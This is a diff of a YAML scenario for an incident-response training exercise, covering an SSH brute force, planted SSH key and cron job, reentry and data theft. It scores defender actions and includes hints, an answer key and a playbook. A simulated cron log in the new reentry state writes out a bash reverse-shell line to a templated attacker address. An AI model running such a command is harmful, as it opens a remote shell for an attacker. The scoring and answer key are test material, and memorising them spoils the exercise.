@@ -7,6 +7,9 @@
 #   3. persistence       Attacker plants an SSH key and a cron job.
 #   4. lateral_movement  Attacker reuses the deploy key to reach the customer portal API.
 #   5. exfiltration      Customer data leaves through srv-app-01. Terminal: breach.
+#
+# Throwing the attacker out is not enough once they have planted the key and the cron job:
+# unless srv-web-02 is reimaged, the cron job lets them back in 2 hours later (reentry).
 
 id: ssh-bruteforce-01
 name: "SSH brute force leading to compromise"
@@ -42,21 +45,27 @@ states:
       block_ip:
         effect: attacker_rotates_ip
         score: +1
-        feedback: "Good, but the attacker has more infrastructure. Keep watching for a new source."
+        feedback: "Good first step, but the attacker simply continued from another address."
       isolate_host:
         target: "{target_host}"
         effect: contained
         business_impact: 20          # srv-web-02 serves the public website
+        message:
+          sender: "Web team"
+          text: "The public website is down and customers are calling. Was {target_host} taken offline on purpose?"
         score: +2
-        feedback: "Contained, but taking the website down was heavier than needed at this stage."
+        feedback: "This stopped the attack, but it also took the public website down. Nobody had broken in yet, so that was more than needed."
       disable_account:
         effect: contained
         business_impact: 5           # breaks the deploy pipeline until re-enabled
+        message:
+          sender: "Web team"
+          text: "Our updates to the website fail: the {compromised_user} account is locked. Can you tell us why?"
         score: +2
-        feedback: "The targeted account can no longer log in. Deploys are blocked until it is re-enabled."
+        feedback: "The account they were about to break into can no longer log in. The website team can't publish updates until it is enabled again."
       close_false_positive:
         score: -3
-        feedback: "This was a real brute force, and it succeeded a few minutes later."
+        feedback: "This was a real brute force attack. Closing it doesn't stop the attacker."
 
   initial_access:
     description: "A login succeeds with the 'deploy' account from the attacker's IP"
@@ -74,23 +83,26 @@ states:
       disable_account+kill_sessions:
         effect: contained
         score: +5
-        feedback: "Ideal: account disabled and the live session killed before the attacker settled in."
+        feedback: "The best response: no new logins, and the attacker thrown out before they could leave anything behind."
       isolate_host:
         target: "{target_host}"
         effect: contained
         business_impact: 20
+        message:
+          sender: "Web team"
+          text: "The public website is down and customers are calling. Was {target_host} taken offline on purpose?"
         score: +3
-        feedback: "Contained, at the cost of the public website. Killing the session was enough."
+        feedback: "This stopped the attacker, but it also took the public website down. Disabling the account and killing its sessions was enough."
       block_ip:
         effect: no_effect
-        feedback: "The attacker is already authenticated. Blocking the IP doesn't end the session."
+        feedback: "The attacker was already logged in. Blocking their address doesn't end that session."
       reset_password:
         effect: no_effect
-        feedback: "A password reset does not terminate the attacker's live SSH session."
+        feedback: "The attacker was already logged in. A new password doesn't end the session they have open."
       reimage_host:
         effect: evidence_lost
         score: -2
-        feedback: "The host was wiped before anyone checked what the attacker did. Evidence lost."
+        feedback: "This wiped the machine before anyone checked what the attacker did there. The evidence is gone."
       close_false_positive:
         score: -5
         feedback: "The attacker is logged in as 'deploy'. Closing as FP let the attack continue."
@@ -112,28 +124,39 @@ states:
         reveals: [authorized_keys, cron_job]
         sets: { persistence_found: true }
         score: +3
-        feedback: "Forensics captured the planted SSH key and cron job."
+        feedback: "This found what the attacker left to get back in: an SSH key and a cron job."
       disable_account+kill_sessions:
         - when: { persistence_found: true }
           effect: contained
           sets: { credentials_revoked: true }
           score: +4
-          feedback: "Session killed and account disabled, with the persistence already scoped."
+          feedback: "The attacker is out, and you already knew what they left behind. Reimaging the machine is what removes it."
+          delayed:
+            after: 2h
+            trigger_scenario_state: reentry
+            unless: { hidden_persistence: false }
         - effect: partially_contained
           sets: { credentials_revoked: true }
           score: +2
-          feedback: "Attacker kicked out, but the planted SSH key and cron job are still on the host."
+          feedback: "This threw the attacker out. But they left an SSH key and a cron job on the machine, which are a way back in."
+          delayed:
+            after: 2h
+            trigger_scenario_state: reentry
+            unless: { hidden_persistence: false }
       reimage_host:
         - when: { persistence_found: true }
           effect: contained
           sets: { hidden_persistence: false }
           business_impact: 10
+          message:
+            sender: "Web team"
+            text: "The website is slow: {target_host} is being reinstalled. Please tell us when it is back."
           score: +3
-          feedback: "Rebuilt after evidence was collected: persistence removed cleanly."
+          feedback: "The evidence was saved first, and reinstalling removed the SSH key and the cron job."
         - effect: evidence_lost
           sets: { hidden_persistence: false }
           score: -2
-          feedback: "Host rebuilt before forensics. Evidence is gone and deploy's credentials were never revoked."
+          feedback: "This wiped the machine before its evidence was collected. And if the 'deploy' account still works, the attacker can come straight back."
           delayed:
             after: 2h
             trigger_scenario_state: initial_access
@@ -142,8 +165,11 @@ states:
         target: "{target_host}"
         effect: partially_contained
         business_impact: 20
+        message:
+          sender: "Web team"
+          text: "The public website is down and customers are calling. Was {target_host} taken offline on purpose?"
         score: +1
-        feedback: "Isolation stops the attacker for now, but persistence remains for when the host returns."
+        feedback: "This stops the attacker for now. But what they left on the machine still works once it is back online, and the website is down."
       close_false_positive:
         score: -5
 
@@ -170,25 +196,116 @@ states:
         reveals: [authorized_keys, cron_job]
         sets: { persistence_found: true }
         score: +2
-        feedback: "Forensics captured the planted SSH key and cron job, but the attacker has already moved on."
+        feedback: "This found the SSH key and the cron job the attacker left, but they had already moved on to another machine."
       disable_account+kill_sessions:
         effect: contained
         sets: { credentials_revoked: true }
         score: +3
-        feedback: "Contained on both hosts. Persistence on srv-web-02 still needs cleanup."
+        feedback: "This threw the attacker out of both machines. What they left on srv-web-02 still has to be removed."
+        delayed:
+          after: 2h
+          trigger_scenario_state: reentry
+          unless: { hidden_persistence: false }
+      reimage_host:
+        - when: { persistence_found: true }
+          target: "{target_host}"
+          sets: { hidden_persistence: false }
+          business_impact: 10
+          message:
+            sender: "Web team"
+            text: "The website is slow: {target_host} is being reinstalled. Please tell us when it is back."
+          score: +1
+          feedback: "This removed the SSH key and the cron job. The attacker had already moved on to srv-app-01, so it didn't stop them."
+        - target: "{target_host}"
+          sets: { hidden_persistence: false, evidence_lost: true }
+          business_impact: 10
+          message:
+            sender: "Web team"
+            text: "The website is slow: {target_host} is being reinstalled. Please tell us when it is back."
+          score: -1
+          feedback: "This wiped the evidence before it was collected, and the attacker had already moved on to srv-app-01."
       isolate_host:
         - target: "{pivot_host}"
           effect: partially_contained
           business_impact: 15        # customer portal API down
+          message:
+            sender: "Customer service"
+            text: "Customers can't log in to their portal any more. Is something wrong with {pivot_host}?"
           score: +2
-          feedback: "Stopped the data theft on srv-app-01; the attacker still holds the deploy account."
+          feedback: "This stopped the data theft on srv-app-01. But the attacker can still use the 'deploy' account, and what they left on srv-web-02."
+          delayed:
+            after: 2h
+            trigger_scenario_state: reentry
+            unless: { hidden_persistence: false }
         - target: "{target_host}"
           effect: no_effect
           business_impact: 20
-          feedback: "The attacker has already moved on to srv-app-01."
+          message:
+            sender: "Web team"
+            text: "The public website is down and customers are calling. Was {target_host} taken offline on purpose?"
+          feedback: "The attacker had already moved on to srv-app-01, so this only took the website down."
       block_ip:
         effect: no_effect
-        feedback: "The attacker now operates from inside the network."
+        feedback: "The attacker was working from inside the network by now, so blocking an outside address didn't stop them."
+      close_false_positive:
+        score: -5
+
+  reentry:
+    description: "The cron job left on srv-web-02 connects to the attacker, who is back inside and looks for the customer data"
+    emits:
+      - template: cron_job_run
+        vars: { host: "{target_host}", user: "{compromised_user}", command_line: "/bin/bash -c 'bash -i >& /dev/tcp/{attacker_ip}/443 0>&1'" }
+      - template: network_flow
+        rate: 2/min
+        vars: { src_host: "{target_host}", dst_ip: "{attacker_ip}", dst_port: "443", bytes: "18000" }
+    alert:
+      rule: "Server connects to a known malicious address"
+      severity: P1
+      source: "{target_host}"
+      target: "{attacker_ip}"
+    damage: 60
+    escalate_after: 20m
+    next: exfiltration
+    actions:
+      collect_forensics:
+        effect: reveals
+        reveals: [authorized_keys, cron_job]
+        sets: { persistence_found: true }
+        score: +2
+        feedback: "This found how the attacker got back in: the SSH key and the cron job they left the first time."
+      reimage_host:
+        - when: { persistence_found: true }
+          effect: contained
+          sets: { hidden_persistence: false }
+          business_impact: 10
+          message:
+            sender: "Web team"
+            text: "The website is slow: {target_host} is being reinstalled. Please tell us when it is back."
+          score: +3
+          feedback: "The evidence was saved first, and reinstalling removed the attacker's way back in."
+        - effect: contained
+          sets: { hidden_persistence: false, evidence_lost: true }
+          business_impact: 10
+          message:
+            sender: "Web team"
+            text: "The website is slow: {target_host} is being reinstalled. Please tell us when it is back."
+          score: +1
+          feedback: "Reinstalling removed the attacker's way back in. But the evidence of how they did it is gone as well."
+      isolate_host:
+        target: "{target_host}"
+        effect: partially_contained
+        business_impact: 20
+        message:
+          sender: "Web team"
+          text: "The public website is down and customers are calling. Was {target_host} taken offline on purpose?"
+        score: +1
+        feedback: "This cuts the attacker off for now. What they left is still on the machine, and the website is down."
+      disable_account+kill_sessions:
+        effect: no_effect
+        feedback: "The attacker came back through the cron job, not through a login, so this didn't stop them."
+      block_ip:
+        effect: no_effect
+        feedback: "The way back in is still on the machine, and the attacker has other addresses."
       close_false_positive:
         score: -5
 
@@ -206,21 +323,69 @@ states:
     damage: 80
 
 terminal_states:
-  contained: { outcome: success }
+  contained:
+    outcome: success
+    actions:                         # what is left to clean up, if the attacker got that far
+      collect_forensics:
+        when: { hidden_persistence: true }
+        effect: reveals
+        reveals: [authorized_keys, cron_job]
+        sets: { persistence_found: true }
+        score: +2
+        feedback: "This found what the attacker left to get back in: an SSH key and a cron job."
+      reimage_host:
+        - when: { hidden_persistence: true, persistence_found: true }
+          sets: { hidden_persistence: false }
+          business_impact: 10
+          message:
+            sender: "Web team"
+            text: "The website is slow: {target_host} is being reinstalled. Please tell us when it is back."
+          score: +2
+          feedback: "The evidence was saved first, and reinstalling removed the SSH key and the cron job. The attacker has no way back."
+        - when: { hidden_persistence: true }
+          effect: evidence_lost
+          sets: { hidden_persistence: false }
+          business_impact: 10
+          message:
+            sender: "Web team"
+            text: "The website is slow: {target_host} is being reinstalled. Please tell us when it is back."
+          score: +1
+          feedback: "This removed what the attacker left to get back in. But it also wiped the evidence, which nobody had collected yet."
   exfiltration: { outcome: breach, damage: 80 }
 
 hints:
   - "Start with the source: click its IP address on the alert. Its page shows which machines it contacted, and what it did there."
   - "Failed logins are only attempts. What matters is whether one worked. Search the logs for `event.action:ssh_login AND event.outcome:success AND host.name:{target_host}`, and look for an address that also has many failures. If there is none, check again a few minutes later."
   - "If a login worked, the attacker is already inside, and blocking their address won't log them out. Which account are they using? Think of what stops it from logging in again, and what ends the sessions it already has open."
-  - "Attackers often leave themselves a way back in. Collect forensics on the machine to find it, and do that before you reimage it: reimaging destroys the evidence."
+  - "Attackers often leave themselves a way back in. Collect forensics on the machine to find it. Reimaging the machine removes it, but destroys the evidence too, so collect first."
   - "Did they reach other machines? Open the page of the account they used, and look for logins on machines it doesn't normally use. Close the incident once the logs show the attacker is no longer active."
 
+answer:
+  classification: true_positive
+  why: "Somebody outside the company tried hundreds of passwords on {target_host}. Nobody at the company asked for that, so it is a real attack, even before a login works."
+
 playbook:
-  - "Triage the brute-force alert: confirm the source IP, the target host and the targeted usernames."
-  - "Hunt for a successful login from the same source (event.outcome:success after the failures)."
-  - "If one succeeded: disable the 'deploy' account and kill its sessions immediately."
-  - "Collect forensics on srv-web-02 before any rebuild: check authorized_keys, cron, bash history."
-  - "Scope lateral movement: any SSH from srv-web-02 to internal hosts with the same account."
-  - "Rebuild srv-web-02 once scoped, rotate deploy's keys, block the attacker IPs at the edge."
-  - "Close as true positive and document the timeline."
+  - do: "Look up the address and the machine named on the alert."
+    why: "It shows what the address did, and that {target_host} can be reached from the internet. Nobody inside the company works from that address."
+  - do: "Search for a successful login from the same address."
+    why: "Failed logins are only attempts. One that works means the attacker is inside, and no alert tells you about it."
+  - do: "Disable the {compromised_user} account and kill its sessions."
+    why: "Disabling the account stops new logins. Killing the sessions throws out the attacker who is already logged in. It takes both: a new password or a blocked address leaves the open session alive."
+    action: disable_account+kill_sessions
+    if_reached: initial_access
+  - do: "Collect forensics on {target_host}."
+    why: "It shows what the attacker left behind. Do it before reimaging, which destroys the evidence."
+    action: collect_forensics
+    if_reached: persistence
+  - do: "Follow the {compromised_user} account to other machines."
+    why: "The attacker used it to log in to {pivot_host} from {target_host}. Any machine they reached has to be checked as well."
+    if_reached: lateral_movement
+  - do: "Reimage {target_host}, after collecting forensics."
+    why: "The attacker left an SSH key and a cron job there as a way back in. Reinstalling the machine removes both."
+    action: reimage_host
+    if_reached: persistence
+  - do: "Block the attacker's address."
+    why: "It stops the password guessing from that address. It doesn't log out somebody who is already in, and the attacker can switch to another address, so don't rely on it alone."
+    action: block_ip
+  - do: "Close the incident as a true positive, once the attacker is out."
+    why: "Closing doesn't stop an attack. Check the logs first: no more activity from the attacker's addresses or the account."
